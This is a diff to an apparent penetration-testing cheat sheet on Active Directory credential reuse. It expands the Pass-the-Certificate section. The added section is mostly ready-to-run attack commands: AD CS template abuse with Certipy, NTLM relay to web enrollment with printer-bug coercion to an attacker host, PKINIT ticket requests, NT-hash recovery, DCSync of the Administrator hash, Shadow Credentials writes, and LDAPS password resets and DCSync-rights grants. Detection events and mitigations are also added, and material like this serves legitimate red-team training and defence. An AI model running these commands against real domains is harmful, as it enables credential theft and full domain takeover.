@@ -14,11 +14,13 @@ tags:
   - ntlm
   - lateral-movement
   - pass-the-certificate
+  - ad-cs
+  - pkinit
 ---
 
 # Pass-the-Hash (PtH), Pass-the-Ticket (PtT) & Pass the Certificate Cheat Sheet
 
-> **Scope:** lateral movement and credential reuse in Active Directory. Placeholders: `$HASH`, `$TARGET`, `$USER`, `$DOMAIN`, `$KEYTAB`, `$CCACHE`.
+> **Scope:** lateral movement and credential reuse in Active Directory. Placeholders: `$HASH`, `$TARGET`, `$USER`, `$DOMAIN`, `$KEYTAB`, `$CCACHE`; §10 adds `$DC`, `$PFX`, `$PFXPASS`, `$CA`, `$TEMPLATE` plus per-target names (`$HOST`, `$VICTIM`, `$CA_HOST`).
 
 **Related:** [[Windows — Password Attacks Cheatsheet]] · [[Linux — Password Attacks Cheatsheet]] · [[Network Services — Password Attacks Cheatsheet]] · [[Password Attacks - Assessment Cheatsheet|Password Attacks - Assessment Cheatsheet]]
 
@@ -32,7 +34,7 @@ tags:
 
 **Pass-the-Key / OverPass-the-Hash**: convert a Kerberos key (RC4/HMAC-MD5, AES128, AES256) into a full TGT. Kerberos-native, so it survives environments where NTLM is disabled — and it looks like normal Kerberos traffic on the wire.
 
-**Pass-the-Certificate**: [PKINIT](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pkca/d0cf1763-3541-4008-a75f-a577fa5e8c5b), short for `Public Key Cryptography for Initial Authentication`, is an extension of the Kerberos protocol that enables the use of public key cryptography during the initial authentication exchange. It is typically used to support user logons via smart cards, which store the private keys. `Pass-the-Certificate` refers to the technique of using X.509 certificates to successfully obtain `Ticket Granting Tickets (TGTs)`. This method is used primarily alongside [attacks against Active Directory Certificate Services (AD CS)](https://www.specterops.io/assets/resources/Certified_Pre-Owned.pdf), as well as in [Shadow Credential](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/f70afbcc-780e-4d91-850c-cfadce5bb15c) attacks.
+**Pass-the-Certificate**: [PKINIT](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pkca/d0cf1763-3541-4008-a75f-a577fa5e8c5b), short for `Public Key Cryptography for Initial Authentication`, is an extension of the Kerberos protocol that enables the use of public key cryptography during the initial authentication exchange. It is typically used to support user logons via smart cards, which store the private keys. `Pass-the-Certificate` refers to the technique of using X.509 certificates to successfully obtain `Ticket Granting Tickets (TGTs)`. This method is used primarily alongside [attacks against Active Directory Certificate Services (AD CS)](https://www.specterops.io/assets/resources/Certified_Pre-Owned.pdf), as well as in [Shadow Credential](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/f70afbcc-780e-4d91-850c-cfadce5bb15c) attacks. In short: **certificate + private key → PKINIT AS-REQ → TGT → ordinary PtT** (§10). The certificate must contain an authentication EKU and map to an AD identity, and the KDC must support PKINIT; if it doesn't, the same cert can often authenticate to LDAPS over Schannel instead (§10.5).
 
 Three practical rules that govern all of the below:
 
@@ -81,6 +83,9 @@ netexec smb $TARGET -u "$USER" -H "$HASH" -d "$DOMAIN" --shares
 | AES256 / `aes256_cts_hmac_sha1` | `sekurlsa::ekeys`, keytab | 64 hex chars | Pass-the-Key (preferred), keytab abuse |
 | DES | `sekurlsa::ekeys` | 16 hex chars | Legacy domains |
 | TGT / TGS | `sekurlsa::tickets /export`, `Rubeus dump`, ccache | `.kirbi` or base64 | PtT |
+| Certificate + key | AD CS enrollment (ESC1–ESC8), `ntlmrelayx --adcs`, pywhisker, stolen PFX | `.pfx` + password, or `.crt`/`.pem` + `.key` | Pass-the-Certificate (PKINIT), LDAPS/Schannel |
+| PKINIT TGT | `gettgtpkinit.py`, `certipy auth` | `.ccache` | PtT with Impacket `-k -no-pass` |
+| AS-REP key | printed by `gettgtpkinit.py` / Rubeus PKINIT | 32/64 hex chars | `getnthash.py` or Rubeus `/getcredentials` — recover the account's NT hash from the PAC |
 
 Impacket takes `-hashes LM:NT`. Pass an empty LM (`-hashes :$HASH`) unless you actually have one.
 
@@ -448,75 +453,166 @@ unset KRB5CCNAME
 - Note clock skew: Kerberos tolerates ~5 minutes. Sync (`sudo ntpdate $DC`) before blaming the ticket.
 
 ---
+
 ## 10. Pass the Certificate
 
-### AD CS NTLM Relay Attack (ESC8)
+**Pass-the-Certificate (PtC)**: a certificate **with its private key** is a credential. PKINIT turns it into a TGT, after which you are back in ordinary PtT territory (§7). Certificate sources: AD CS template abuse (§10.1), NTLM relay to web enrollment (§10.2), Shadow Credentials (§10.4), a PFX/key found on disk, or a forged Golden Certificate from a compromised CA. Theft/forgery maps to [T1649](https://attack.mitre.org/techniques/T1649/); reuse maps to [T1550.003](https://attack.mitre.org/techniques/T1550/003/).
 
-ESC8—as described in the [Certified Pre-Owned paper](https://www.specterops.io/assets/resources/Certified_Pre-Owned.pdf)—is an NTLM relay attack targeting an ADCS HTTP endpoint. ADCS supports multiple enrollment methods, including web enrollment, which by default occurs over HTTP. A certificate authority configured to allow web enrollment typically hosts the following application at /CertSrv.
+Requirements — check these before debugging the tool:
 
-Attackers can use Impacket’s [ntlmrelayx](https://github.com/fortra/impacket/blob/master/examples/ntlmrelayx.py) to listen for inbound connections and relay them to the web enrollment service using the following command:
+- **EKU**: Client Auth (`1.3.6.1.5.5.7.3.2`), Smart Card Logon (`1.3.6.1.4.1.311.20.2.2`), PKINIT Client Auth (`1.3.6.1.5.2.3.4`), or Any Purpose (`2.5.29.37.0`).
+- **Identity mapping**: users via `SAN:UPN`, machines via `SAN:dNSName`. On domains enforcing [KB5014754](https://support.microsoft.com/en-us/topic/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers-ad2c23b0-15d8-4340-a468-4d4f3b4fde8f) strong binding, the cert also needs the SID extension `1.3.6.1.4.1.311.25.2` — a UPN-only cert can be rejected.
+- **KDC support**: the DC needs its own cert with Smart Card Logon EKU. No PKINIT → `KDC_ERR_PADATA_TYPE_NOSUPP` → §10.5.
+- Clock skew <5 min, as everywhere else (§9).
 
-```bash
-impacket-ntlmrelayx -t http://<web-enrollment-service-machine-ip>/certsrv/certfnsh.asp --adcs -smb2support --template KerberosAuthentication
-```
+### 10.1 Certificate first: AD CS enrollment abuse
 
-**Note:** The value passed to `--template` may be different in other environments. This is simply the certificate template which is used by Domain Controllers for authentication. This can be enumerated with tools like [certipy](https://github.com/ly4k/Certipy).
-
-One way to force machine accounts to authenticate against arbitrary hosts is by exploiting the [printer bug](https://github.com/dirkjanm/krbrelayx/blob/master/printerbug.py). This attack requires the targeted machine account to have the `Printer Spooler` service running. The command below forces `10.129.234.109 (DC01)` to attempt authentication against `10.10.16.12 (attacker host)`:
-
-```bash
-python3 printerbug.py INLANEFREIGHT.LOCAL/wwhite:"package5shores_topher1"@10.129.234.109 10.10.16.12
-```
-
-We can now perform a `Pass-the-Certificate` attack to obtain a TGT as `DC01$`. One way to do this is by using [gettgtpkinit.py](https://github.com/dirkjanm/PKINITtools/blob/master/gettgtpkinit.py). First, let's clone the repository and install the dependencies:
+Enumerate with [Certipy](https://github.com/ly4k/Certipy) (v5+), request a cert for a privileged identity, then authenticate with it:
 
 ```bash
-git clone https://github.com/dirkjanm/PKINITtools.git && cd PKINITtools python3 -m venv .venv
-source .venv/bin/activate
-pip3 install -r requirements.txt
+certipy find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip "$DC" -text -enabled
+
+# ESC1 — enrollee supplies subject. Use -dns for machine accounts, -sid where strong binding is enforced.
+certipy req -u "$USER@$DOMAIN" -p "$PASS" -dc-ip "$DC" \
+  -target "$CA_HOST" -ca "$CA" -template "$TEMPLATE" \
+  -upn "$ADMIN@$DOMAIN" -sid "$ADMIN_SID"
+# -> admin.pfx (certificate + private key)
+
+# ESC2/ESC3 — enrolment agent requests on behalf of a victim
+certipy req -u "$USER@$DOMAIN" -p "$PASS" -dc-ip "$DC" \
+  -target "$CA_HOST" -ca "$CA" -template "$TEMPLATE" \
+  -pfx "$AGENT.pfx" -on-behalf-of "$NETBIOS\\$ADMIN"
+
+# One-shot PKINIT: writes a .ccache and recovers the NT hash from the PAC
+certipy auth -pfx "$ADMIN.pfx" -dc-ip "$DC"
 ```
 
-**Note:** If you encounter error stating `"Error detecting the version of libcrypto"`, it can be fixed by installing the [oscrypto](https://github.com/wbond/oscrypto) library.
+`-upn`/`-dns` must match the target's `userPrincipalName`/`dNSHostName`. For a machine account use `-dns "$HOST.$DOMAIN"` and include its SID. If the cert has no usable UPN/SID, `certipy auth -pfx ... -username "$USER" -domain "$DOMAIN"` forces the principal. ESC4–ESC7 and ESC9–ESC17 are separate misconfiguration chains — see the [Certipy wiki](https://github.com/ly4k/Certipy/wiki).
+
+### 10.2 ESC8 — NTLM relay to AD CS web enrollment
+
+Web enrollment lives at `http://$CA_HOST/certsrv/` and accepts NTLM without signing/EPA. Coerce a privileged account to authenticate to your relay, relay that auth to `/certsrv/certfnsh.asp`, and receive a certificate in the victim's name ([ESC8](https://www.specterops.io/assets/resources/Certified_Pre-Owned.pdf), [write-up](https://dirkjanm.io/ntlm-relaying-to-ad-certificate-services/)).
 
 ```bash
-pip3 install -I git+https://github.com/wbond/oscrypto.git
+# 1. Relay listener — Impacket (writes <victim>.pfx into cwd)
+impacket-ntlmrelayx -t "http://$CA_HOST/certsrv/certfnsh.asp" --adcs \
+  -smb2support --template "$TEMPLATE"
+
+# Certipy v5 equivalent (listens on 445, relays to the same endpoint)
+certipy relay -target "http://$CA_HOST" -template "$TEMPLATE"
+
+# 2. Coerce $COERCE_HOST to call back to $ATTACKER_IP
+python3 printerbug.py "$DOMAIN/$USER:$PASS@$COERCE_HOST" "$ATTACKER_IP"
 ```
+
+`--template` must fit the relayed account: `DomainController` for a DC (a DC is not in Domain Computers, so `Computer` fails), `Computer` for a member server/workstation, `User`/`KerberosAuthentication` for a user. "No certificate templates could be found" usually means the wrong template.
+
+The printer bug needs the `Printer Spooler` service on the victim and an authenticated trigger. Alternatives: [PetitPotam](https://github.com/topotam/PetitPotam) (MS-EFSR; unauthenticated against a DC, no Spooler needed), Coercer, DFSCoerce. The relay needs SMB signing not enforced on the inbound session and no EPA/channel binding on the CA's IIS endpoint; HTTPS without EPA is relayable too.
+
+### 10.3 PFX → TGT with PKINIT
+
+**PKINITtools** ([tools](https://github.com/dirkjanm/PKINITtools), [write-up](https://dirkjanm.io/ntlm-relaying-to-ad-certificate-services/)):
 
 ```bash
-python3 gettgtpkinit.py -cert-pfx ../krbrelayx/DC01\$.pfx -dc-ip 10.129.234.109 'inlanefreight.local/dc01$' /tmp/dc.ccache
+git clone https://github.com/dirkjanm/PKINITtools
+cd PKINITtools
+python3 -m venv .venv && source .venv/bin/activate
+pip3 install -r requirements.txt        # or: pip3 install impacket minikerberos
+# "Error detecting the version of libcrypto"? pip3 install -I git+https://github.com/wbond/oscrypto.git
+
+# Domain/username is the sAMAccountName; escape the trailing $ of a machine account
+python3 gettgtpkinit.py -cert-pfx "$PFX" -pfx-pass "$PFXPASS" -dc-ip "$DC" \
+  "$DOMAIN/$USER" "$CCACHE"
+python3 gettgtpkinit.py -cert-pfx "$PFX" -pfx-pass "$PFXPASS" -dc-ip "$DC" \
+  "$DOMAIN/${HOST}\$" "$CCACHE"
+# PEM instead of PFX: -cert-pem "$CERT" -key-pem "$KEY" (no -pfx-pass)
+# Save the "AS-REP encryption key" printed on success -> $AS_REP_KEY
 ```
 
-Once we successfully obtain a TGT, we're back in familiar Pass-the-Ticket (PtT) territory. As the domain controller's machine account, we can perform a DCSync attack to, for example, retrieve the NTLM hash of the domain administrator account:
+**Certipy / Rubeus shortcuts:**
 
 ```bash
-export KRB5CCNAME=/tmp/dc.ccache
-impacket-secretsdump -k -no-pass -dc-ip 10.129.234.109 -just-dc-user Administrator 'INLANEFREIGHT.LOCAL/DC01$'@DC01.INLANEFREIGHT.LOCAL
+certipy auth -pfx "$PFX" -dc-ip "$DC"      # TGT (.ccache) + NT hash in one step
 ```
 
-### Shadow Credentials (msDS-KeyCredentialLink)
+```cmd
+Rubeus.exe asktgt /user:$USER /domain:$DOMAIN /dc:$DC /certificate:$PFX /password:$PFXPASS /ptt /nowrap
+Rubeus.exe asktgt /user:$USER /domain:$DOMAIN /dc:$DC /certificate:$PFX /password:$PFXPASS /getcredentials /nowrap
+```
 
-[Shadow Credentials](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab) refers to an Active Directory attack that abuses the [msDS-KeyCredentialLink](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/f70afbcc-780e-4d91-850c-cfadce5bb15c)attribute of a victim user. This attribute stores public keys that can be used for authentication via PKINIT. In BloodHound, the `AddKeyCredentialLink` edge indicates that one user has write permissions over another user's `msDS-KeyCredentialLink` attribute, allowing them to take control of that user.
-
-We can use [pywhisker](https://github.com/ShutdownRepo/pywhisker) to perform this attack from a Linux system. The command below generates an `X.509 certificate` and writes the `public key` to the victim user's `msDS-KeyCredentialLink` attribute:
+Rubeus also accepts a base64 PFX as `/certificate:`. `/getcredentials` — or PKINITtools `getnthash.py` — recovers the account's NT hash from the PAC via U2U (Kerberos THEFT5):
 
 ```bash
-pywhisker --dc-ip 10.129.234.109 -d INLANEFREIGHT.LOCAL -u wwhite -p 'package5shores_topher1' --target jpinkman --action add
+export KRB5CCNAME="$CCACHE"
+python3 PKINITtools/getnthash.py -key "$AS_REP_KEY" -dc-ip "$DC" "$DOMAIN/$USER"
 ```
 
-Once a pfx file was created with a password we can get a valid TGT as the victim:
+Now use the TGT like any other ccache — e.g. DCSync as the relayed DC machine account:
 
 ```bash
-python3 gettgtpkinit.py -cert-pfx ../eFUVVTPf.pfx -pfx-pass 'bmRH4LK7UwPrAOfvIx6W' -dc-ip 10.129.234.109 INLANEFREIGHT.LOCAL/jpinkman /tmp/jpinkman.ccache
+export KRB5CCNAME="$CCACHE"
+impacket-secretsdump -k -no-pass -dc-ip "$DC" -just-dc-user Administrator \
+  "$DOMAIN/${HOST}\$@$DC_FQDN"
 ```
 
-We can then use PTT
+To get admin access to the *original* host with that machine TGT, use S4U2Self instead of forging a silver ticket:
 
+```bash
+# URL format: kerberos+ccache://DOMAIN\\HOST$:file.ccache@DC  (escaping is required)
+python3 PKINITtools/gets4uticket.py \
+  "kerberos+ccache://$DOMAIN\\\\${HOST}\\\$:$CCACHE@$DC" \
+  "cifs/$HOST.$DOMAIN@$DOMAIN" "$DOMAIN/Administrator" admin.ccache
+```
 
-### No PKINIT?
+### 10.4 Shadow Credentials (msDS-KeyCredentialLink)
 
-In certain environments, an attacker may be able to obtain a certificate but be unable to use it for pre-authentication as specific victims (e.g., a domain controller machine account) due to the KDC not supporting the appropriate EKU. The tool [PassTheCert](https://github.com/AlmondOffSec/PassTheCert/) was created for such situations. It can be used to authenticate against LDAPS using a certificate and perform various attacks (e.g., changing passwords or granting DCSync rights). This attack is outside the scope of this module but is worth reading about [here](https://offsec.almond.consulting/authenticating-with-certificates-when-pkinit-is-not-supported.html).
+[Shadow Credentials](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab) abuse the `msDS-KeyCredentialLink` attribute, which stores public keys usable for PKINIT. In BloodHound this is the `AddKeyCredentialLink` edge. Prereqs: domain functional level and DCs at Server 2016+, the DC has a cert/keys, and you can write the victim's attribute (`GenericWrite`/`WriteProperty`). `KDC_ERR_PADATA_TYPE_NOSUPP` here means the DC has no suitable cert.
+
+**pywhisker** ([tool](https://github.com/ShutdownRepo/pywhisker)) — generate the key pair, write the public key, receive a PFX:
+
+```bash
+python3 pywhisker.py -d "$DOMAIN" -u "$USER" -p "$PASS" --dc-ip "$DC" \
+  --target "$VICTIM" --action add --filename "$PFX_BASENAME" -P "$PFXPASS"
+# -> <PFX_BASENAME>.pfx ; then §10.3 with $VICTIM as $IDENTITY
+```
+
+**Certipy v5** does add + PKINIT + hash recovery in one command:
+
+```bash
+certipy shadow -u "$USER@$DOMAIN" -p "$PASS" -dc-ip "$DC" -account "$VICTIM" auto
+# -> victim.ccache + NT hash
+```
+
+Set `KRB5CCNAME` and continue with PtH/PtT (§4, §7). Clean up — this attribute persists and is a loud indicator:
+
+```bash
+python3 pywhisker.py -d "$DOMAIN" -u "$USER" -p "$PASS" --dc-ip "$DC" \
+  --target "$VICTIM" --action remove --device-id "$DEVICE_ID"   # or --action clear
+```
+
+Note: user objects cannot edit their own `msDS-KeyCredentialLink`, but computer objects can (only when none exists yet) — useful when your context is a relayed machine account.
+
+### 10.5 No PKINIT? Authenticate with Schannel/LDAPS
+
+Some DCs won't do PKINIT (typically the DC cert lacks Smart Card Logon EKU). LDAP(S) still supports certificate authentication via Schannel. [PassTheCert](https://github.com/AlmondOffSec/PassTheCert) authenticates to LDAPS with a cert and performs directory actions ([details](https://offsec.almond.consulting/authenticating-with-certificates-when-pkinit-is-not-supported.html)); this is beyond this module's scope.
+
+```bash
+# Split the PFX into a certificate and a key
+certipy cert -pfx "$PFX" -nokey -out "$CERT"
+certipy cert -pfx "$PFX" -nocert -out "$KEY"
+
+python3 passthecert.py -action whoami -crt "$CERT" -key "$KEY" -domain "$DOMAIN" -dc-ip "$DC"
+python3 passthecert.py -action modify_user -crt "$CERT" -key "$KEY" -domain "$DOMAIN" -dc-ip "$DC" \
+  -target "$USER" -new-pass "$NEWPASS"
+python3 passthecert.py -action modify_user -crt "$CERT" -key "$KEY" -domain "$DOMAIN" -dc-ip "$DC" \
+  -target "$USER" -elevate          # grant DCSync rights; -revert-elevate to undo
+python3 passthecert.py -action ldap-shell -crt "$CERT" -key "$KEY" -domain "$DOMAIN" -dc-ip "$DC"
+```
+
+Certipy can also force the Schannel path: `certipy auth -pfx "$PFX" -dc-ip "$DC" -ldap-shell`. pywhisker supports Schannel authentication with `--use-schannel -crt "$CERT" -key "$KEY"`.
 
 ---
+
 ## 11. Detection Notes
 
 Useful for both blue-team tuning and knowing what will get you caught.
@@ -531,24 +627,34 @@ Useful for both blue-team tuning and knowing what will get you caught.
 | `4768`/`4769` with RC4 when AES is expected | DC security log — downgrade |
 | Ticket for a host with no prior interactive logon | 4768/4769 correlation |
 | Task Scheduler-created tasks | 4698 |
+| 4768 using certificate pre-auth (`Certificate Issuer`/`Serial Number`) | DC security log — Pass-the-Certificate |
+| `msDS-KeyCredentialLink` written on a user/computer | 5136 (Directory Service Changes) — Shadow Credentials |
+| `POST /certsrv/certfnsh.asp` from an unusual host; cert issued to a DC/machine | CA IIS logs + CA audit — ESC8 |
+| Coerced auth from a DC to a workstation (MS-RPRN / MS-EFSR) | 4624 type 3 on the relay host, 4768/4769 on the DC |
 
-Controls that actually break these paths: NTLM disabled or restricted via `RestrictNTLM*` policy, Protected Users group (no NTLM, no RC4, no delegation), Credential Guard, LSA protection (`RunAsPPL`), Restricted Admin off, and LAPS for local admin uniqueness.
+Controls that actually break these paths: NTLM disabled or restricted via `RestrictNTLM*` policy, Protected Users group (no NTLM, no RC4, no delegation), Credential Guard, LSA protection (`RunAsPPL`), Restricted Admin off, and LAPS for local admin uniqueness. For the certificate paths: disable web enrollment over HTTP and enable EPA/channel binding ([KB5005413](https://support.microsoft.com/en-us/topic/kb5005413-mitigating-ntlm-relay-attacks-on-active-directory-certificate-services-ad-cs-3612b773-4043-4aa9-b23d-b87910cd3429)), disable Print Spooler, enforce strong certificate binding ([KB5014754](https://support.microsoft.com/en-us/topic/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers-ad2c23b0-15d8-4340-a468-4d4f3b4fde8f)), and gate authentication templates with manager approval / restricted enrollment rights.
 
 ---
 
 ## 12. Pitfalls & Troubleshooting
 
-| Symptom                                    | Cause                                                                                 |
-| ------------------------------------------ | ------------------------------------------------------------------------------------- |
-| `STATUS_LOGON_FAILURE` with a valid hash   | Local account + UAC restrictions → set `LocalAccountTokenFilterPolicy`                |
-| Auth succeeds, command execution denied    | Account isn't local admin / not in `Remote Management Users`                          |
-| `Access Denied` on a second hop            | Type 3 logon has no delegated creds → PtT with a forwarded TGT, or pivot              |
-| `KRB_AP_ERR_SKEW`                          | Clock drift >5 min                                                                    |
-| Ticket loads, everything still denied      | Wrong SPN, expired ticket, or ticket for a different service class                    |
-| `sekurlsa::ekeys` shows only `des_cbc_md4` | Known Mimikatz/Win10 bug — use Rubeus                                                 |
-| `impacket-wmiexec -k` hangs                | Missing/invalid `KRB5CCNAME`, or SPN mismatch (`-k` needs a valid ccache, not a hash) |
-| RDP `pth` refused                          | Restricted Admin disabled on target                                                   |
-| WinRM 5985 closed                          | WinRM not enabled — PtH can't fix that                                                |
+| Symptom                                    | Cause                                                                                                      |
+| ------------------------------------------ | ---------------------------------------------------------------------------------------------------------- |
+| `STATUS_LOGON_FAILURE` with a valid hash   | Local account + UAC restrictions → set `LocalAccountTokenFilterPolicy`                                     |
+| Auth succeeds, command execution denied    | Account isn't local admin / not in `Remote Management Users`                                               |
+| `Access Denied` on a second hop            | Type 3 logon has no delegated creds → PtT with a forwarded TGT, or pivot                                   |
+| `KRB_AP_ERR_SKEW`                          | Clock drift >5 min                                                                                         |
+| Ticket loads, everything still denied      | Wrong SPN, expired ticket, or ticket for a different service class                                         |
+| `sekurlsa::ekeys` shows only `des_cbc_md4` | Known Mimikatz/Win10 bug — use Rubeus                                                                      |
+| `impacket-wmiexec -k` hangs                | Missing/invalid `KRB5CCNAME`, or SPN mismatch (`-k` needs a valid ccache, not a hash)                      |
+| RDP `pth` refused                          | Restricted Admin disabled on target                                                                        |
+| WinRM 5985 closed                          | WinRM not enabled — PtH can't fix that                                                                     |
+| `KDC_ERR_PADATA_TYPE_NOSUPP`               | KDC has no PKINIT support / DC cert lacks Smart Card Logon EKU → §10.5 (Schannel)                          |
+| "No certificate templates could be found"  | Wrong `--template` for the relayed principal — `DomainController` for a DC, `Computer` for a member server |
+| Printer bug produces no callback           | Spooler disabled or SMB signing enforced → PetitPotam / Coercer                                            |
+| `Error detecting the version of libcrypto` | PKINITtools dependency — `pip3 install -I git+https://github.com/wbond/oscrypto.git`                       |
+| PKINIT fails on a valid-looking cert       | Missing auth EKU, UPN/dNSName/SID mismapping, or clock skew (§10)                                          |
+| PFX rejected by `gettgtpkinit.py`/Rubeus   | Wrong `-pfx-pass`/`/password`, or base64 supplied where a file is expected                                 |
 
 ---
 
@@ -559,5 +665,7 @@ Controls that actually break these paths: NTLM disabled or restricted via `Restr
 - [Impacket](https://github.com/SecureAuthCorp/impacket) — `psexec`, `smbexec`, `wmiexec`, `atexec`, `getTGT`, `ticketConverter`
 - [NetExec](https://www.netexec.wiki/) · [evil-winrm](https://github.com/Hackplayers/evil-winrm)
 - [KeyTabExtract](https://github.com/sosdave/KeyTabExtract) · [Linikatz](https://github.com/CiscoCXSecurity/linikatz)
+- Certificates: [Certified Pre-Owned](https://www.specterops.io/assets/resources/Certified_Pre-Owned.pdf) · [Certipy + wiki](https://github.com/ly4k/Certipy/wiki) · [PKINITtools](https://github.com/dirkjanm/PKINITtools) ([write-up](https://dirkjanm.io/ntlm-relaying-to-ad-certificate-services/)) · [pywhisker](https://github.com/ShutdownRepo/pywhisker) · [printerbug.py](https://github.com/dirkjanm/krbrelayx/blob/master/printerbug.py) · [PetitPotam](https://github.com/topotam/PetitPotam)
+- [PassTheCert](https://github.com/AlmondOffSec/PassTheCert) ([blog](https://offsec.almond.consulting/authenticating-with-certificates-when-pkinit-is-not-supported.html)) · [Shadow Credentials](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab) · [AD CS relay mitigation (KB5005413)](https://support.microsoft.com/en-us/topic/kb5005413-mitigating-ntlm-relay-attacks-on-active-directory-certificate-services-ad-cs-3612b773-4043-4aa9-b23d-b87910cd3429)
 - [ccache definition](https://web.mit.edu/kerberos/krb5-1.12/doc/basic/ccache_def.html) · [RHEL Windows Integration Guide](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/7/html/windows_integration_guide/ch-configuring_authentication)
 - [Logon type reference](https://eventlogxp.com/blog/logon-type-what-does-it-mean/)
